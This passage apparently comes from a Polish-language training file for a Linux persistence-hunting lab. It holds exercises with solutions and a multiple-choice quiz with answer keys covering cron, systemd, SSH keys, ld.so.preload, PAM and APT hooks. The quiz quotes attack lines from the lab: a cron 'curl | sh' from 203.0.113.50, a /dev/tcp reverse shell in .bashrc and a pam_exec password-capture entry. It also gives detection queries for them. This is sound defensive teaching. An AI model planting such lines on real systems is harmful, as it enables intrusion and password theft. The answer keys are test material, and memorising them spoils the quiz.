+      "solution": "FP bez bazy to pliki legalne, ale nie należące do żadnego pakietu: konfiguracje dodane przy budowie obrazu Dockera (docker-clean, docker-gzip-indexes…), dowiązania w *.wants tworzone przez skrypty postinst (deb-systemd-helper), /etc/profile i .bashrc kopiowane z /etc/skel lub base-files przy instalacji. Ograniczenie: baza/FIM od pierwszego dnia (snapshot obrazu złotego), inwentarz zmian, lista znanych plików obrazu, wskaźniki treści o wyższej precyzji. Metoda bez bazy pozostaje wartościowa jako pierwsza siatka — znalazła wszystkie 8 mechanizmy — ale wymaga ręcznej weryfikacji."
+    },
+    {
+      "prompt": "Biblioteka z /etc/ld.so.preload załadowała się 82 razy w trakcie scenariusza. Wyjaśnij mechanizm, ryzyko dla obrońcy i jak bezpiecznie badać taki host.",
+      "hint": "Konstruktor, każdy proces dynamiczny, zaufane narzędzia.",
+      "solution": "Loader dynamiczny (ld-linux) przed uruchomieniem programu ładuje biblioteki z /etc/ld.so.preload do każdego procesu z dynamicznym łączeniem; funkcja __attribute__((constructor)) wykonuje się przed main. W labie konstruktor tylko dopisywał do pliku, ale prawdziwy może przechwytywać funkcje libc (readdir, open, fopen) i ukrywać pliki/procesy przed ls, ps, netstat — rootkit w przestrzeni użytkownika. Ryzyko dla obrońcy: każde polecenie diagnostyczne wykonuje kod atakującego. Badanie: statyczne binarki z nośnika (busybox-static), analiza offline obrazu dysku, osquery/EDR, ldd jako szybki test; usunąć preload jako pierwszy krok sprzątania."
+    },
+    {
+      "prompt": "Napisz reguły auditd wykrywające zakładanie mechanizmów trwałości z labu (co najmniej 6 miejsc).",
+      "hint": "-w ... -p wa -k persistence.",
+      "solution": "-w /etc/cron.d -p wa -k persistence\n-w /etc/crontab -p wa -k persistence\n-w /var/spool/cron -p wa -k persistence\n-w /etc/systemd/system -p wa -k persistence\n-w /etc/ld.so.preload -p wa -k preload\n-w /etc/pam.d -p wa -k pam\n-w /etc/update-motd.d -p wa -k persistence\n-w /etc/apt/apt.conf.d -p wa -k persistence\n-w /root/.ssh -p wa -k rootkey\n(+ authorized_keys użytkowników, /etc/profile.d, /etc/udev/rules.d, /etc/modules-load.d). Każda zmiana poza oknem wdrożenia lub bez ticketu → alert; auid wskaże człowieka (19/03)."
+    },
+    {
+      "prompt": "Pam_exec z expose_authtok działał od nieznanego czasu. Jakie działania naprawcze poza usunięciem wpisu są konieczne?",
+      "hint": "Hasła, klucze, zasięg, inne systemy.",
+      "solution": "Skrypt dostawał hasło każdego logowania przez PAM (SSH z hasłem, su, sudo, login) — trzeba założyć, że hasła wszystkich kont, które logowały się od ctime pliku common-auth, są znane atakującemu: rotacja haseł tych kont (także w innych systemach, jeśli używano tych samych), unieważnienie sesji, przegląd logowań po czasie zmiany (auth.log z kolektora, 19/02), wymuszenie MFA, rozważenie logowania tylko kluczami. Przywrócić common-auth z pakietu/bazy (pam-auth-update), sprawdzić inne pliki w /etc/pam.d i obecność obcych modułów pam_*.so (dpkg -S)."
+    },
+    {
+      "prompt": "Zaprojektuj zapytania osquery do ciągłego polowania na trwałość z labu.",
+      "hint": "crontab, systemd_units, authorized_keys, file.",
+      "solution": "SELECT * FROM crontab WHERE command LIKE '%curl%|%sh%' OR command LIKE '%/dev/tcp%';\nSELECT id, path, fragment_path FROM systemd_units WHERE fragment_path LIKE '/etc/systemd/system/%' AND id NOT IN (/* inwentarz */);\nSELECT * FROM authorized_keys;  -- porównanie z inwentarzem kluczy\nSELECT * FROM file WHERE path IN ('/etc/ld.so.preload') ;  -- sam fakt istnienia = alert\nSELECT path, mtime, ctime FROM file WHERE directory IN ('/etc/cron.d','/etc/update-motd.d','/etc/apt/apt.conf.d') AND ctime - mtime > 86400;  -- timestomping\nSELECT pid, key, value FROM process_envs WHERE key IN ('LD_PRELOAD','JAVA_TOOL_OPTIONS');\nHarmonogram co 15 min, wyniki różnicowe do SIEM (19/06)."
+    },
+    {
+      "prompt": "Na serwerze z aplikacją Spring Boot wymień 5 miejsc trwałości specyficznych dla Javy i sposób wykrycia każdego.",
+      "hint": "webshell, JAR, agent, konfiguracja, scheduler.",
+      "solution": "1) Webshell .jsp w webapps Tomcata — FIM na katalogu, porównanie z artefaktem. 2) Dodatkowy/podmieniony JAR w lib/ lub BOOT-INF/lib — sumy kontrolne względem repozytorium artefaktów, podpisy (17/09). 3) -javaagent w JAVA_TOOL_OPTIONS / jednostce systemd / setenv.sh — osquery process_envs, auditd na jednostkach. 4) Zmieniona konfiguracja (application.yml z nowym endpointem/aktuatorem, inny url bazy) — konfiguracja z Git, FIM, diff z repo. 5) Zadanie w schedulerze aplikacji (Quartz w bazie) lub nowe konto administratora aplikacji — audyt aplikacji, przegląd tabel QRTZ_*. Najlepiej: niezmienny obraz kontenera i wdrożenia tylko z potoku."
+    },
+    {
+      "prompt": "Kiedy czyścić serwer, a kiedy go odbudować? Zastosuj kryteria do labu.",
+      "hint": "Zaufanie, baza, rootkit, koszt.",
+      "solution": "Czyścić można, gdy: jest wiarygodna baza (FIM), znany wektor wejścia, brak oznak rootkita (moduły jądra, ukrywanie), zakres ograniczony i zweryfikowany ponownym polowaniem. Odbudować, gdy: zmienione binarki/biblioteki systemowe, ld.so.preload z przechwytywaniem libc lub moduł jądra (narzędzia nie są wiarygodne), brak bazy, długi czas obecności atakującego, serwer krytyczny. Lab: była baza i wszystkie 8 mechanizmy znalezione, ale był ld.so.preload — w realnym incydencie bezpieczniej odbudować z obrazu (infrastruktura jako kod) i przenieść dane po weryfikacji; lab pokazuje czyszczenie dla nauki."
+    },
+    {
+      "prompt": "Przygotuj raport z polowania (5 sekcji) dla zespołu i kierownictwa na podstawie labu.",
+      "hint": "Podsumowanie, znaleziska, oś czasu, działania, rekomendacje.",
+      "solution": "1) Podsumowanie: na srv-app01 znaleziono 8 mechanizmów trwałości (cron, systemd, klucz SSH, .bashrc, ld.so.preload, PAM z przechwytywaniem haseł, MOTD, hak APT) + 4 powiązane pliki; wszystkie usunięte, weryfikacja czysta. 2) Znaleziska: tabela plik — mechanizm — MITRE — dowód (hash, ctime). 3) Oś czasu po ctime: jedna sesja; mtime podrobione na 4 plikach. 4) Działania: zabezpieczenie dowodów, usunięcie (preload najpierw), przywrócenie PAM, rotacja haseł i kluczy, łatka wektora. 5) Rekomendacje: FIM i auditd na miejscach trwałości (alert ciągły), inwentarz zmian, osquery, docelowo odbudowa serwera z obrazu i niezmienna infrastruktura."
+    }
+  ],
+  "quiz": [
+    {
+      "question": "Nowy plik w /etc/cron.d z curl | sh — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez systemd udającą komponent systemu",
+        "B": "Powłoka zwrotna przy każdym logowaniu",
+        "C": "Trwałość przez cron z timestompingiem",
+        "D": "Trwałość przez klucz SSH"
+      },
+      "correct": "C",
+      "explanation": "Lab: cron.",
+      "code": "apt-compat-check: */10 … curl -s http://203.0.113.50/u | sh; mtime 2025, ctime dziś."
+    },
+    {
+      "question": "Nowy plik w /etc/cron.d z curl | sh — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Porównanie z bazą, historia logowań deploy",
+        "B": "dpkg -S (brak właściciela), stat (ctime)",
+        "C": "systemctl list-timers, dpkg -S",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: cron.",
+      "code": "apt-compat-check: */10 … curl -s http://203.0.113.50/u | sh; mtime 2025, ctime dziś."
+    },
+    {
+      "question": "Nowy plik w /etc/cron.d z curl | sh — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "B": "Usunięcie jednostki, timera i dowiązania",
+        "C": "Usunięcie linii, rotacja hasła deploy",
+        "D": "Usunięcie, PermitRootLogin no, inwentarz kluczy"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: cron.",
+      "code": "apt-compat-check: */10 … curl -s http://203.0.113.50/u | sh; mtime 2025, ctime dziś."
+    },
+    {
+      "question": "Usługa dbus-org…update z timerem — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez cron z timestompingiem",
+        "B": "Trwałość przez klucz SSH",
+        "C": "Powłoka zwrotna przy każdym logowaniu",
+        "D": "Trwałość przez systemd udającą komponent systemu"
+      },
+      "correct": "D",
+      "explanation": "Lab: systemd.",
+      "code": "Jednostka i timer w /etc/systemd/system + dowiązanie w timers.target.wants."
+    },
+    {
+      "question": "Usługa dbus-org…update z timerem — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "dpkg -S (brak właściciela), stat (ctime)",
+        "B": "Porównanie z bazą, historia logowań deploy",
+        "C": "systemctl list-timers, dpkg -S",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: systemd.",
+      "code": "Jednostka i timer w /etc/systemd/system + dowiązanie w timers.target.wants."
+    },
+    {
+      "question": "Usługa dbus-org…update z timerem — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie jednostki, timera i dowiązania",
+        "B": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "C": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "D": "Usunięcie linii, rotacja hasła deploy"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: systemd.",
+      "code": "Jednostka i timer w /etc/systemd/system + dowiązanie w timers.target.wants."
+    },
+    {
+      "question": "Klucz SSH „backup@prod-db01” u roota — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Powłoka zwrotna przy każdym logowaniu",
+        "B": "Trwałość przez klucz SSH",
+        "C": "Trwałość przez cron z timestompingiem",
+        "D": "Trwałość przez systemd udającą komponent systemu"
+      },
+      "correct": "B",
+      "explanation": "Lab: ssh_keys.",
+      "code": "Nowa linia w /root/.ssh/authorized_keys."
+    },
+    {
+      "question": "Klucz SSH „backup@prod-db01” u roota — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "systemctl list-timers, dpkg -S",
+        "B": "Porównanie z bazą, historia logowań deploy",
+        "C": "dpkg -S (brak właściciela), stat (ctime)",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: ssh_keys.",
+      "code": "Nowa linia w /root/.ssh/authorized_keys."
+    },
+    {
+      "question": "Klucz SSH „backup@prod-db01” u roota — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie jednostki, timera i dowiązania",
+        "B": "Usunięcie linii, rotacja hasła deploy",
+        "C": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "D": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: ssh_keys.",
+      "code": "Nowa linia w /root/.ssh/authorized_keys."
+    },
+    {
+      "question": ".bashrc z /dev/tcp — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez klucz SSH",
+        "B": "Trwałość przez cron z timestompingiem",
+        "C": "Trwałość przez systemd udającą komponent systemu",
+        "D": "Powłoka zwrotna przy każdym logowaniu"
+      },
+      "correct": "D",
+      "explanation": "Lab: shell_init.",
+      "code": "Linia z nohup i /dev/tcp/203.0.113.50/443 w ~deploy/.bashrc."
+    },
+    {
+      "question": ".bashrc z /dev/tcp — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Porównanie z bazą, historia logowań deploy",
+        "B": "systemctl list-timers, dpkg -S",
+        "C": "dpkg -S (brak właściciela), stat (ctime)",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: shell_init.",
+      "code": "Linia z nohup i /dev/tcp/203.0.113.50/443 w ~deploy/.bashrc."
+    },
+    {
+      "question": ".bashrc z /dev/tcp — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie jednostki, timera i dowiązania",
+        "B": "Usunięcie linii, rotacja hasła deploy",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Usunięcie, PermitRootLogin no, inwentarz kluczy"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: shell_init.",
+      "code": "Linia z nohup i /dev/tcp/203.0.113.50/443 w ~deploy/.bashrc."
+    },
+    {
+      "question": "ldd pokazuje obcą bibliotekę przed libc — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez systemd udającą komponent systemu",
+        "B": "Trwałość przez /etc/ld.so.preload",
+        "C": "Trwałość przez klucz SSH",
+        "D": "Trwałość przez cron z timestompingiem"
+      },
+      "correct": "B",
+      "explanation": "Lab: 82 załadowań.",
+      "code": "/usr/lib/…/libsystemd-helper.so.0 w każdym procesie."
+    },
+    {
+      "question": "ldd pokazuje obcą bibliotekę przed libc — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "cat /etc/ld.so.preload, dpkg -S biblioteki",
+        "B": "systemctl list-timers, dpkg -S",
+        "C": "dpkg -S (brak właściciela), stat (ctime)",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: 82 załadowań.",
+      "code": "/usr/lib/…/libsystemd-helper.so.0 w każdym procesie."
+    },
+    {
+      "question": "ldd pokazuje obcą bibliotekę przed libc — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "B": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "C": "Usunąć NAJPIERW, użyć zaufanych binarek",
+        "D": "Usunięcie jednostki, timera i dowiązania"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: 82 załadowań.",
+      "code": "/usr/lib/…/libsystemd-helper.so.0 w każdym procesie."
+    },
+    {
+      "question": "pam_exec z expose_authtok w common-auth — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez systemd udającą komponent systemu",
+        "B": "Trwałość przez klucz SSH",
+        "C": "Trwałość przez cron z timestompingiem",
+        "D": "Przechwytywanie haseł przy logowaniu"
+      },
+      "correct": "D",
+      "explanation": "Lab: pam.",
+      "code": "Pierwsza linia: auth optional pam_exec.so quiet expose_authtok /usr/local/sbin/.pwlog."
+    },
+    {
+      "question": "pam_exec z expose_authtok w common-auth — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "systemctl list-timers, dpkg -S",
+        "B": "Fingerprint, logowania tym kluczem (auth.log)",
+        "C": "dpkg --verify / porównanie z bazą, skrypt .pwlog",
+        "D": "dpkg -S (brak właściciela), stat (ctime)"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: pam.",
+      "code": "Pierwsza linia: auth optional pam_exec.so quiet expose_authtok /usr/local/sbin/.pwlog."
+    },
+    {
+      "question": "pam_exec z expose_authtok w common-auth — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Przywrócić plik, zmienić WSZYSTKIE hasła",
+        "B": "Usunięcie jednostki, timera i dowiązania",
+        "C": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "D": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: pam.",
+      "code": "Pierwsza linia: auth optional pam_exec.so quiet expose_authtok /usr/local/sbin/.pwlog."
+    },
+    {
+      "question": "Nowy skrypt w /etc/update-motd.d — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez cron z timestompingiem",
+        "B": "Trwałość przez MOTD",
+        "C": "Trwałość przez systemd udającą komponent systemu",
+        "D": "Trwałość przez klucz SSH"
+      },
+      "correct": "B",
+      "explanation": "Lab: motd.",
+      "code": "99-sysinfo wykonywany przy każdym logowaniu SSH."
+    },
+    {
+      "question": "Nowy skrypt w /etc/update-motd.d — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "systemctl list-timers, dpkg -S",
+        "B": "dpkg -S (brak właściciela), stat (ctime)",
+        "C": "Fingerprint, logowania tym kluczem (auth.log)",
+        "D": "Treść skryptu, właściciel pakietu"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: motd.",
+      "code": "99-sysinfo wykonywany przy każdym logowaniu SSH."
+    },
+    {
+      "question": "Nowy skrypt w /etc/update-motd.d — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "B": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "C": "Usunięcie jednostki, timera i dowiązania",
+        "D": "Usunięcie, FIM na katalogu"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: motd.",
+      "code": "99-sysinfo wykonywany przy każdym logowaniu SSH."
+    },
+    {
+      "question": "APT::Update::Pre-Invoke w apt.conf.d — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez hak menedżera pakietów",
+        "B": "Trwałość przez systemd udającą komponent systemu",
+        "C": "Trwałość przez klucz SSH",
+        "D": "Trwałość przez cron z timestompingiem"
+      },
+      "correct": "A",
+      "explanation": "Lab: apt_hooks.",
+      "code": "99periodic-check uruchamia /usr/local/sbin/.upd."
+    },
+    {
+      "question": "APT::Update::Pre-Invoke w apt.conf.d — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Fingerprint, logowania tym kluczem (auth.log)",
+        "B": "systemctl list-timers, dpkg -S",
+        "C": "Lista apt.conf.d, dpkg -S",
+        "D": "dpkg -S (brak właściciela), stat (ctime)"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: apt_hooks.",
+      "code": "99periodic-check uruchamia /usr/local/sbin/.upd."
+    },
+    {
+      "question": "APT::Update::Pre-Invoke w apt.conf.d — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "B": "Usunięcie haka i skryptu",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Usunięcie jednostki, timera i dowiązania"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: apt_hooks.",
+      "code": "99periodic-check uruchamia /usr/local/sbin/.upd."
+    },
+    {
+      "question": "Ukryte pliki w /usr/local/sbin — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez cron z timestompingiem",
+        "B": "Trwałość przez systemd udającą komponent systemu",
+        "C": "Trwałość przez klucz SSH",
+        "D": "Ładunki mechanizmów trwałości"
+      },
+      "correct": "D",
+      "explanation": "Lab: hidden_bins.",
+      "code": ".pwlog i .upd — nazwy zaczynające się od kropki."
+    },
+    {
+      "question": "Ukryte pliki w /usr/local/sbin — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "dpkg -S (brak właściciela), stat (ctime)",
+        "B": "systemctl list-timers, dpkg -S",
+        "C": "Skąd wywoływane (grep po konfiguracji)",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: hidden_bins.",
+      "code": ".pwlog i .upd — nazwy zaczynające się od kropki."
+    },
+    {
+      "question": "Ukryte pliki w /usr/local/sbin — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "B": "Usunąć razem z mechanizmem",
+        "C": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "D": "Usunięcie jednostki, timera i dowiązania"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: hidden_bins.",
+      "code": ".pwlog i .upd — nazwy zaczynające się od kropki."
+    },
+    {
+      "question": "mtime 2025, ctime dzisiejszy — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Timestomping",
+        "B": "Trwałość przez cron z timestompingiem",
+        "C": "Trwałość przez systemd udającą komponent systemu",
+        "D": "Trwałość przez klucz SSH"
+      },
+      "correct": "A",
+      "explanation": "Lab: timestomp.",
+      "code": "Plik konfiguracyjny „stary”, ale ctime świeży."
+    },
+    {
+      "question": "mtime 2025, ctime dzisiejszy — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "systemctl list-timers, dpkg -S",
+        "B": "stat, oś czasu ctime",
+        "C": "dpkg -S (brak właściciela), stat (ctime)",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: timestomp.",
+      "code": "Plik konfiguracyjny „stary”, ale ctime świeży."
+    },
+    {
+      "question": "mtime 2025, ctime dzisiejszy — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Oś czasu po ctime, nie mtime",
+        "B": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "C": "Usunięcie jednostki, timera i dowiązania",
+        "D": "Usunięcie, PermitRootLogin no, inwentarz kluczy"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: timestomp.",
+      "code": "Plik konfiguracyjny „stary”, ale ctime świeży."
+    },
+    {
+      "question": "Polowanie bez bazy daje kilkanaście pozycji — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez cron z timestompingiem",
+        "B": "Trwałość przez klucz SSH",
+        "C": "Trwałość przez systemd udającą komponent systemu",
+        "D": "Fałszywe alarmy metody bez bazy"
+      },
+      "correct": "D",
+      "explanation": "Lab: 14 FP.",
+      "code": "Pliki z obrazu, dowiązania systemd, /etc/profile."
+    },
+    {
+      "question": "Polowanie bez bazy daje kilkanaście pozycji — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "systemctl list-timers, dpkg -S",
+        "B": "Fingerprint, logowania tym kluczem (auth.log)",
+        "C": "dpkg -S, kontekst pliku",
+        "D": "dpkg -S (brak właściciela), stat (ctime)"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: 14 FP.",
+      "code": "Pliki z obrazu, dowiązania systemd, /etc/profile."
+    },
+    {
+      "question": "Polowanie bez bazy daje kilkanaście pozycji — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "B": "Usunięcie jednostki, timera i dowiązania",
+        "C": "Baza/FIM, inwentarz zmian",
+        "D": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: 14 FP.",
+      "code": "Pliki z obrazu, dowiązania systemd, /etc/profile."
+    },
+    {
+      "question": "Legalny cron backup-db — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez klucz SSH",
+        "B": "Trwałość przez cron z timestompingiem",
+        "C": "Trwałość przez systemd udającą komponent systemu",
+        "D": "Udokumentowana zmiana administratora"
+      },
+      "correct": "D",
+      "explanation": "Lab: inventory.",
+      "code": "Plik spoza pakietów w /etc/cron.d."
+    },
+    {
+      "question": "Legalny cron backup-db — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Inwentarz (ticket CHG)",
+        "B": "systemctl list-timers, dpkg -S",
+        "C": "Fingerprint, logowania tym kluczem (auth.log)",
+        "D": "dpkg -S (brak właściciela), stat (ctime)"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: inventory.",
+      "code": "Plik spoza pakietów w /etc/cron.d."
+    },
+    {
+      "question": "Legalny cron backup-db — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie jednostki, timera i dowiązania",
+        "B": "Wpis w inwentarzu, brak alertu",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Usunięcie, PermitRootLogin no, inwentarz kluczy"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: inventory.",
+      "code": "Plik spoza pakietów w /etc/cron.d."
+    },
+    {
+      "question": "Usunięto usługę, wraca po restarcie — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zostawiony timer lub inny mechanizm",
+        "B": "Trwałość przez systemd udającą komponent systemu",
+        "C": "Trwałość przez cron z timestompingiem",
+        "D": "Trwałość przez klucz SSH"
+      },
+      "correct": "A",
+      "explanation": "Pułapki.",
+      "code": "Po reboot znów działa."
+    },
+    {
+      "question": "Usunięto usługę, wraca po restarcie — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "dpkg -S (brak właściciela), stat (ctime)",
+        "B": "list-timers, pełne polowanie",
+        "C": "systemctl list-timers, dpkg -S",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Pułapki.",
+      "code": "Po reboot znów działa."
+    },
+    {
+      "question": "Usunięto usługę, wraca po restarcie — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie jednostki, timera i dowiązania",
+        "B": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Usunąć wszystkie elementy, weryfikacja"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Pułapki.",
+      "code": "Po reboot znów działa."
+    },
+    {
+      "question": "ls nie pokazuje pliku, który widać w obrazie dysku — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez systemd udającą komponent systemu",
+        "B": "Trwałość przez klucz SSH",
+        "C": "Rootkit/biblioteka preload ukrywa pliki",
+        "D": "Trwałość przez cron z timestompingiem"
+      },
+      "correct": "C",
+      "explanation": "Rootkit.",
+      "code": "Różnica między hostem a analizą offline."
+    },
+    {
+      "question": "ls nie pokazuje pliku, który widać w obrazie dysku — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Fingerprint, logowania tym kluczem (auth.log)",
+        "B": "systemctl list-timers, dpkg -S",
+        "C": "dpkg -S (brak właściciela), stat (ctime)",
+        "D": "Analiza offline, statyczne narzędzia"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Rootkit.",
+      "code": "Różnica między hostem a analizą offline."
+    },
+    {
+      "question": "ls nie pokazuje pliku, który widać w obrazie dysku — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Odbudowa serwera z obrazu",
+        "B": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Usunięcie jednostki, timera i dowiązania"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Rootkit.",
+      "code": "Różnica między hostem a analizą offline."
+    },
+    {
+      "question": "JAVA_TOOL_OPTIONS z -javaagent w jednostce — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez systemd udającą komponent systemu",
+        "B": "Trwałość w JVM przez agenta",
+        "C": "Trwałość przez cron z timestompingiem",
+        "D": "Trwałość przez klucz SSH"
+      },
+      "correct": "B",
+      "explanation": "Java.",
+      "code": "Agent ładowany do każdej JVM z /tmp/.a.jar."
+    },
+    {
+      "question": "JAVA_TOOL_OPTIONS z -javaagent w jednostce — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Fingerprint, logowania tym kluczem (auth.log)",
+        "B": "dpkg -S (brak właściciela), stat (ctime)",
+        "C": "osquery process_envs, jednostka systemd",
+        "D": "systemctl list-timers, dpkg -S"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Java.",
+      "code": "Agent ładowany do każdej JVM z /tmp/.a.jar."
+    },
+    {
+      "question": "JAVA_TOOL_OPTIONS z -javaagent w jednostce — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie jednostki, timera i dowiązania",
+        "B": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Usunięcie, FIM na jednostkach"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Java.",
+      "code": "Agent ładowany do każdej JVM z /tmp/.a.jar."
+    },
+    {
+      "question": "Nowy .jsp w katalogu aplikacji Tomcata — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez klucz SSH",
+        "B": "Trwałość przez systemd udającą komponent systemu",
+        "C": "Webshell",
+        "D": "Trwałość przez cron z timestompingiem"
+      },
+      "correct": "C",
+      "explanation": "Java.",
+      "code": "Plik spoza artefaktu wdrożenia."
+    },
+    {
+      "question": "Nowy .jsp w katalogu aplikacji Tomcata — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
